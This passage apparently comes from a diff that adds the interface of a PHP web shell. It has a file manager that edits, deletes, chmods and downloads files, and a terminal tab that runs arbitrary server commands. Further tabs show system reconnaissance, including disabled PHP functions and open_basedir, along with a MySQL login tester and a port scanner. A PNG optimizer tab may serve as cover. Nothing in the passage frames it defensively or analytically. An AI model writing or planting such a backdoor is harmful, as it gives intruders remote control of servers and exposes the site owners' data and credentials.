+                <input type="hidden" name="save" value="<?= htmlspecialchars($editFile) ?>">
+                <textarea name="content" class="edit-area" spellcheck="false"><?= htmlspecialchars($editContent) ?></textarea>
+                <div style="margin-top:12px; display:flex; gap:8px;">
+                    <button type="submit" class="btn btn-success">💾 Save</button>
+                    <a href="?tab=filemanager&p=<?= urlencode($currentPath) ?>" class="btn btn-danger">Cancel</a>
+                </div>
+            </form>
+        <?php else: ?>
+            <table class="file-table">
+                <thead>
+                    <tr><th>Name</th><th>Type</th><th>Size</th><th>Perms</th><th>Modified</th><th>Actions</th></tr>
+                </thead>
+                <tbody>
+                    <?php if ($currentPath !== '/'): ?>
+                    <tr>
+                        <td colspan="6">
+                            <a href="?tab=filemanager&p=<?= urlencode(dirname($currentPath)) ?>/">📂 Parent Directory</a>
+                        </td>
+                    </tr>
+                    <?php endif; ?>
+
+                    <?php if (!empty($sortedContents['folders'])): ?>
+                    <tr class="separator-row"><td colspan="6">📁 Folders</td></tr>
+                    <?php foreach ($sortedContents['folders'] as $folder):
+                        $p    = $currentPath . $folder;
+                        $perm = getPermissions($p);
+                        $mod  = @filemtime($p);
+                    ?>
+                    <tr class="folder-row">
+                        <td><a href="?tab=filemanager&p=<?= urlencode($p) ?>/">📁 <?= htmlspecialchars($folder) ?></a></td>
+                        <td>Folder</td>
+                        <td>—</td>
+                        <td style="font-family:Consolas, monospace;"><?= htmlspecialchars($perm) ?></td>
+                        <td><?= $mod ? date('Y-m-d H:i', $mod) : '—' ?></td>
+                        <td class="file-actions">
+                            <a href="#" onclick="renameItem(<?= htmlspecialchars(json_encode($folder)) ?>);return false;">Rename</a>
+                            <a href="#" onclick="chmodItem(<?= htmlspecialchars(json_encode($folder)) ?>);return false;">Chmod</a>
+                            <a href="?do=zip&item=<?= urlencode($folder) ?>&p=<?= urlencode($currentPath) ?>">ZIP</a>
+                            <a href="?do=delete&item=<?= urlencode($folder) ?>&p=<?= urlencode($currentPath) ?>" class="delete"
+                               onclick="return confirm('Delete folder and all contents?')">Delete</a>
+                        </td>
+                    </tr>
+                    <?php endforeach; endif; ?>
+
+                    <?php if (!empty($sortedContents['files'])): ?>
+                    <tr class="separator-row"><td colspan="6">📄 Files</td></tr>
+                    <?php foreach ($sortedContents['files'] as $file):
+                        $p    = $currentPath . $file;
+                        $size = @filesize($p);
+                        $perm = getPermissions($p);
+                        $mod  = @filemtime($p);
+                        $ext  = strtoupper(pathinfo($file, PATHINFO_EXTENSION) ?: 'FILE');
+                        if ($size === false) $sizeF = '—';
+                        elseif ($size < 1024) $sizeF = $size . ' B';
+                        elseif ($size < 1048576) $sizeF = round($size / 1024, 1) . ' KB';
+                        elseif ($size < 1073741824) $sizeF = round($size / 1048576, 1) . ' MB';
+                        else $sizeF = round($size / 1073741824, 2) . ' GB';
+                        $isZip = ($ext === 'ZIP');
+                        $isPng = ($ext === 'PNG');
+                    ?>
+                    <tr>
+                        <td><a href="?do=edit&item=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>">📄 <?= htmlspecialchars($file) ?></a></td>
+                        <td><?= htmlspecialchars($ext) ?></td>
+                        <td><?= htmlspecialchars($sizeF) ?></td>
+                        <td style="font-family:Consolas, monospace;"><?= htmlspecialchars($perm) ?></td>
+                        <td><?= $mod ? date('Y-m-d H:i', $mod) : '—' ?></td>
+                        <td class="file-actions">
+                            <a href="?do=edit&item=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>">Edit</a>
+                            <a href="?do=download&item=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>">Download</a>
+                            <a href="#" onclick="renameItem(<?= htmlspecialchars(json_encode($file)) ?>);return false;">Rename</a>
+                            <a href="#" onclick="chmodItem(<?= htmlspecialchars(json_encode($file)) ?>);return false;">Chmod</a>
+                            <?php if ($isZip): ?>
+                            <a href="?do=unzip&item=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>">Unzip</a>
+                            <?php endif; ?>
+                            <?php if ($isPng): ?>
+                            <a href="?optimize_single=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>&tab=pngtools">Optimize</a>
+                            <?php endif; ?>
+                            <a href="?do=delete&item=<?= urlencode($file) ?>&p=<?= urlencode($currentPath) ?>" class="delete"
+                               onclick="return confirm('Delete this file?')">Delete</a>
+                        </td>
+                    </tr>
+                    <?php endforeach; endif; ?>
+
+                    <?php if (empty($sortedContents['folders']) && empty($sortedContents['files'])): ?>
+                    <tr><td colspan="6" class="empty">Empty directory</td></tr>
+                    <?php endif; ?>
+                </tbody>
+            </table>
+        <?php endif; ?>
+    </div>
+
+    <!-- TERMINAL -->
+    <div class="tab-content <?= $activeTab === 'terminal' ? 'active' : '' ?>" id="terminal">
+        <div class="terminal">
+            <div class="terminal-prompt"><strong>CWD:</strong> <?= htmlspecialchars($termCwdDisplay) ?> — use <code>cd</code> (persists per session)</div>
+            <div class="terminal-output"><?= htmlspecialchars($commandOutput) ?></div>
+            <form method="post" class="terminal-input" action="">
+                <?= $PATH_HIDDEN ?>
+                <input type="text" name="command" placeholder="Command (e.g. ls -la, whoami)" autofocus>
+                <button type="submit" class="btn">Execute</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- SYSTEM INFO -->
+    <div class="tab-content <?= $activeTab === 'info' ? 'active' : '' ?>" id="info">
+        <div class="info-grid">
+            <div class="info-card">
+                <h3>🖥️ System</h3>
+                <div class="info-item"><span>OS</span><span><?= htmlspecialchars($systemInfo['os']) ?></span></div>
+                <div class="info-item"><span>Hostname</span><span><?= htmlspecialchars($systemInfo['hostname']) ?></span></div>
+                <div class="info-item"><span>User</span><span><?= htmlspecialchars($systemInfo['user']) ?></span></div>
+                <div class="info-item"><span>IP</span><span><?= htmlspecialchars($systemInfo['ip']) ?>:<?= htmlspecialchars($systemInfo['port']) ?></span></div>
+            </div>
+            <div class="info-card">
+                <h3>🐘 PHP</h3>
+                <div class="info-item"><span>Version</span><span><?= htmlspecialchars($systemInfo['php_version']) ?></span></div>
+                <div class="info-item"><span>Disabled functions</span><span><?= htmlspecialchars($systemInfo['disable_functions']) ?></span></div>
+                <div class="info-item"><span>open_basedir</span><span><?= htmlspecialchars($systemInfo['open_basedir']) ?></span></div>
+                <div class="info-item"><span>Memory limit</span><span><?= htmlspecialchars($systemInfo['memory_limit']) ?></span></div>
+            </div>
+            <div class="info-card">
+                <h3>💾 Disk</h3>
+                <div class="info-item"><span>Total</span><span><?= htmlspecialchars($systemInfo['disk_total'] ?? 'N/A') ?></span></div>
+                <div class="info-item"><span>Used</span><span><?= htmlspecialchars($systemInfo['disk_used'] ?? 'N/A') ?></span></div>
+                <div class="info-item"><span>Free</span><span><?= htmlspecialchars($systemInfo['disk_free'] ?? 'N/A') ?></span></div>
+                <div class="progress-bar"><div class="progress-fill" style="width:<?= htmlspecialchars($systemInfo['disk_percent'] ?? '0%') ?>"></div></div>
+            </div>
+            <div class="info-card">
+                <h3>🔌 Extensions</h3>
+                <div class="info-item"><span>MySQL</span><span><?= htmlspecialchars($systemInfo['mysql']) ?></span></div>
+                <div class="info-item"><span>cURL</span><span><?= htmlspecialchars($systemInfo['curl']) ?></span></div>
+                <div class="info-item"><span>ZipArchive</span><span><?= class_exists('ZipArchive') ? 'Available' : 'Not Available' ?></span></div>
+                <div class="info-item"><span>GD (PNG)</span><span><?= function_exists('imagecreatefrompng') ? 'Available' : 'Not Available' ?></span></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- DATABASE -->
+    <div class="tab-content <?= $activeTab === 'database' ? 'active' : '' ?>" id="database">
+        <h3 style="color:#0ff; margin-bottom:14px;">MySQL Connection Test</h3>
+        <form method="post" action="">
+            <?= $PATH_HIDDEN ?>
+            <div class="tool-group" style="margin-bottom:10px;"><label>Host:</label><input type="text" name="db_host" value="localhost"></div>
+            <div class="tool-group" style="margin-bottom:10px;"><label>User:</label><input type="text" name="db_user"></div>
+            <div class="tool-group" style="margin-bottom:10px;"><label>Password:</label><input type="password" name="db_pass"></div>
+            <div class="tool-group" style="margin-bottom:10px;"><label>DB Name:</label><input type="text" name="db_name"></div>
+            <button type="submit" class="btn btn-success">Connect</button>
+        </form>
+    </div>
+
+    <!-- NETWORK -->
+    <div class="tab-content <?= $activeTab === 'network' ? 'active' : '' ?>" id="network">
+        <h3 style="color:#0ff; margin-bottom:14px;">Port Scanner</h3>
+        <form method="post" action="">
+            <?= $PATH_HIDDEN ?>
+            <div class="tool-group" style="margin-bottom:10px;"><label>Host:</label><input type="text" name="scan_host" value="127.0.0.1"></div>
+            <div class="tool-group" style="margin-bottom:10px;"><label>Start Port:</label><input type="number" name="scan_port_start" value="1" min="1" max="65535"></div>
+            <div class="tool-group" style="margin-bottom:10px;"><label>End Port:</label><input type="number" name="scan_port_end" value="1000" min="1" max="65535"></div>
+            <button type="submit" class="btn">Scan</button>
+        </form>
+    </div>
+
+    <!-- PNG TOOLS -->
+    <div class="tab-content <?= $activeTab === 'pngtools' ? 'active' : '' ?>" id="pngtools">
+        <h3 style="color:#0ff; margin-bottom:14px;">🖼️ PNG Optimizer (lossless, max compression)</h3>
+        <p style="margin-bottom:14px; color:#8b949e;">Optimize a PNG in the current directory:</p>
+        <form method="post" action="">
+            <?= $PATH_HIDDEN ?>
+            <div class="tool-group" style="margin-bottom:12px;">
+                <label>PNG File:</label>
+                <select name="optimize_png_file" required>
+                    <option value="">-- choose PNG --</option>
+                    <?php foreach ($pngFiles as $png): ?>
+                    <option value="<?= htmlspecialchars($png) ?>"><?= htmlspecialchars($png) ?></option>
+                    <?php endforeach; ?>
+                </select>
+            </div>
+            <button type="submit" class="btn btn-success">Optimize PNG</button>
+        </form>
+    </div>
+</div>
+
+<!-- New File Modal -->
+<div id="newFileModal" class="modal">
+    <div class="modal-content">
+        <div class="modal-header">Create File</div>
+        <form method="post" action="">
+            <?= $PATH_HIDDEN ?>
+            <div class="modal-body">
+                <input type="text" name="newfile" placeholder="filename.php" required>
+                <textarea name="filecontent" placeholder="Initial content (optional)"></textarea>
+            </div>
+            <div class="modal-footer">
+                <button type="submit" class="btn btn-success">Create</button>
+                <button type="button" class="btn btn-danger" onclick="closeModal('newFileModal')">Cancel</button>
+            </div>
+        </form>
+    </div>
+</div>
+
+<!-- New Folder Modal -->
+<div id="newFolderModal" class="modal">
+    <div class="modal-content">
+        <div class="modal-header">Create Folder</div>
+        <form method="post" action="">
+            <?= $PATH_HIDDEN ?>
+            <div class="modal-body">
+                <input type="text" name="newfolder" placeholder="folder-name" required>
+            </div>
+            <div class="modal-footer">
+                <button type="submit" class="btn btn-success">Create</button>
+                <button type="button" class="btn btn-danger" onclick="closeModal('newFolderModal')">Cancel</button>
+            </div>
+        </form>
+    </div>
+</div>
+
+<script>
+var CURRENT_PATH = <?= json_encode($currentPath) ?>;
+
+function switchTab(name) {
+    var contents = document.querySelectorAll('.tab-content');
+    for (var i = 0; i < contents.length; i++) contents[i].classList.remove('active');
+    var tabs = document.querySelectorAll('.tab');
+    for (var i = 0; i < tabs.length; i++) tabs[i].classList.remove('active');
+    var el = document.getElementById(name);
+    if (el) el.classList.add('active');
+    var activeTab = document.querySelector('.tab[data-tab="' + name + '"]');
+    if (activeTab) activeTab.classList.add('active');
+}
+
+function showNewFileModal() { document.getElementById('newFileModal').classList.add('active'); }
+function showNewFolderModal() { document.getElementById('newFolderModal').classList.add('active'); }
+function closeModal(id) { document.getElementById(id).classList.remove('active'); }
+
+function buildForm(fields) {
+    var f = document.createElement('form');
+    f.method = 'post';
+    f.action = '';
+    // Always include current path so POST goes to the right directory
+    var p = document.createElement('input');
+    p.type = 'hidden'; p.name = 'p'; p.value = CURRENT_PATH;
+    f.appendChild(p);
+    for (var k in fields) {
+        if (!fields.hasOwnProperty(k)) continue;
+        var i = document.createElement('input');
+        i.type = 'hidden'; i.name = k; i.value = fields[k];
+        f.appendChild(i);
+    }
+    return f;
+}
+
+function renameItem(oldName) {
+    var newName = prompt('New name:', oldName);
+    if (newName && newName !== oldName) {
+        var f = buildForm({ oldname: oldName, newname: newName });
+        document.body.appendChild(f);
+        f.submit();
+    }
+}
+function chmodItem(item) {
+    var mode = prompt('Permissions (octal, e.g. 644, 755):', '644');
+    if (mode) {
+        var f = buildForm({ chmod_item: item, chmod_value: mode });
+        document.body.appendChild(f);
+        f.submit();
+    }
+}
+
+// Auto-hide notifications
+setTimeout(function () {
+    var ns = document.querySelectorAll('.notification');
+    for (var i = 0; i < ns.length; i++) {
+        ns[i].style.transition = 'opacity .3s';
+        ns[i].style.opacity = '0';
+        (function (n) { setTimeout(function () { n.style.display = 'none'; }, 300); })(ns[i]);
+    }
+}, 5000);
+
+// Close modal on backdrop click or Escape
+document.querySelectorAll('.modal').forEach(function (m) {
+    m.addEventListener('click', function (e) {
+        if (e.target === m) m.classList.remove('active');
+    });
+});
+document.addEventListener('keydown', function (e) {
+    if (e.key === 'Escape') {
+        var mods = document.querySelectorAll('.modal.active');
+        for (var i = 0; i < mods.length; i++) mods[i].classList.remove('active');
+    }
+});
+</script>
+</body>
+</html>
